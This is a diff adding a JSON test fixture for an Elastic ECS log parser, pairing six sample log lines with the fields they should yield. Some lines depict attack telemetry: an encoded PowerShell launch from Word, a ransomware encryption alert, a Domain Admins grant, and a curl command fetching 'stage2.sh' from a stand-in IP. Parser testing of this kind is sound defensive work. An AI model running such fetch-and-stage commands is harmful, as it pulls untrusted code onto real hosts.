@@ -1,0 +1,71 @@
+[
+  {
+    "label": "ecs-process-creation-elastic-agent",
+    "line": "{\"@timestamp\":\"2026-03-04T11:02:13.441Z\",\"event\":{\"code\":\"4688\",\"category\":[\"process\"],\"action\":\"start\",\"kind\":\"event\",\"outcome\":\"success\"},\"process\":{\"name\":\"powershell.exe\",\"executable\":\"C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe\",\"command_line\":\"powershell -enc SQBFAFgA\",\"pid\":7712,\"parent\":{\"name\":\"winword.exe\",\"pid\":4408}},\"user\":{\"name\":\"amcguire\",\"domain\":\"CORP\"},\"host\":{\"name\":\"FIN-WS-2214\",\"os\":{\"family\":\"windows\"}},\"message\":\"Process created\"}",
+    "wantParser": "elastic-ecs",
+    "wantFields": {
+      "processName": "powershell.exe",
+      "parentProcess": "winword.exe",
+      "commandLine": "powershell -enc SQBFAFgA",
+      "eventId": "4688",
+      "outcome": "success",
+      "user": "amcguire",
+      "hostname": "FIN-WS-2214"
+    }
+  },
+  {
+    "label": "ecs-malware-prevention-file-and-technique",
+    "line": "{\"@timestamp\":\"2026-03-04T11:40:02.004Z\",\"event\":{\"kind\":\"alert\",\"category\":[\"malware\"],\"action\":\"prevention\",\"type\":[\"denied\"],\"outcome\":\"success\"},\"process\":{\"name\":\"cryptor.exe\",\"parent\":{\"name\":\"explorer.exe\"}},\"file\":{\"name\":\"report.docx.locked\",\"path\":\"C:\\\\Users\\\\mturner\\\\Documents\\\\report.docx.locked\"},\"threat\":{\"technique\":{\"id\":[\"T1486\"],\"name\":[\"Data Encrypted for Impact\"]}},\"host\":{\"name\":\"FIN-WS-0094\"},\"user\":{\"name\":\"mturner\"}}",
+    "wantParser": "elastic-ecs",
+    "wantFields": {
+      "processName": "cryptor.exe",
+      "parentProcess": "explorer.exe",
+      "fileName": "report.docx.locked",
+      "filePath": "C:\\Users\\mturner\\Documents\\report.docx.locked",
+      "mitreTechniqueId": "T1486"
+    }
+  },
+  {
+    "label": "ecs-web-request-url-method-status-agent",
+    "line": "{\"@timestamp\":\"2026-03-04T12:15:44.112Z\",\"event\":{\"category\":[\"web\"],\"action\":\"http-request\",\"kind\":\"event\",\"outcome\":\"failure\"},\"url\":{\"full\":\"https://portal.example.com/admin/export?all=1\",\"path\":\"/admin/export\"},\"http\":{\"request\":{\"method\":\"post\"},\"response\":{\"status_code\":403}},\"user_agent\":{\"original\":\"curl/7.68.0\"},\"source\":{\"ip\":\"203.0.113.44\"},\"destination\":{\"ip\":\"10.20.0.11\",\"port\":443},\"user\":{\"name\":\"svc_report\"}}",
+    "wantParser": "elastic-ecs",
+    "wantFields": {
+      "requestUrl": "https://portal.example.com/admin/export?all=1",
+      "httpMethod": "POST",
+      "httpStatus": "403",
+      "userAgent": "curl/7.68.0",
+      "outcome": "failure",
+      "sourceIp": "203.0.113.44",
+      "destinationIp": "10.20.0.11"
+    }
+  },
+  {
+    "label": "ecs-privilege-grant-names-the-target-principal",
+    "line": "{\"@timestamp\":\"2026-03-04T13:01:09.887Z\",\"event\":{\"category\":[\"iam\"],\"action\":\"added-user-account-to-group\",\"kind\":\"event\",\"code\":\"4728\",\"outcome\":\"success\"},\"user\":{\"name\":\"helpdesk1\",\"target\":{\"name\":\"svc_backup\",\"group\":{\"name\":\"Domain Admins\"}}},\"host\":{\"name\":\"DC-01\"}}",
+    "wantParser": "elastic-ecs",
+    "wantFields": {
+      "targetUser": "svc_backup",
+      "eventId": "4728",
+      "user": "helpdesk1"
+    }
+  },
+  {
+    "label": "ecs-executable-only-no-basename",
+    "line": "{\"@timestamp\":\"2026-03-04T13:44:51.300Z\",\"event\":{\"category\":[\"process\"],\"action\":\"exec\",\"kind\":\"event\"},\"process\":{\"executable\":\"/usr/bin/curl\",\"command_line\":\"curl -s http://198.51.100.9/stage2.sh\"},\"host\":{\"name\":\"api-07\"},\"user\":{\"name\":\"deploy\"}}",
+    "wantParser": "elastic-ecs",
+    "wantFields": {
+      "processName": "/usr/bin/curl",
+      "commandLine": "curl -s http://198.51.100.9/stage2.sh"
+    }
+  },
+  {
+    "label": "ecs-symbolic-event-code-is-kept-as-stated",
+    "line": "{\"@timestamp\":\"2026-03-04T14:09:33.015Z\",\"event\":{\"category\":[\"authentication\"],\"action\":\"user-login\",\"kind\":\"event\",\"code\":\"USER_LOGIN_FAILED\",\"outcome\":\"failure\"},\"source\":{\"ip\":\"198.51.100.73\"},\"user\":{\"name\":\"rkhan\"},\"host\":{\"name\":\"sso-02\"}}",
+    "wantParser": "elastic-ecs",
+    "wantFields": {
+      "eventId": "USER_LOGIN_FAILED",
+      "outcome": "failure",
+      "sourceIp": "198.51.100.73"
+    }
+  }
+]
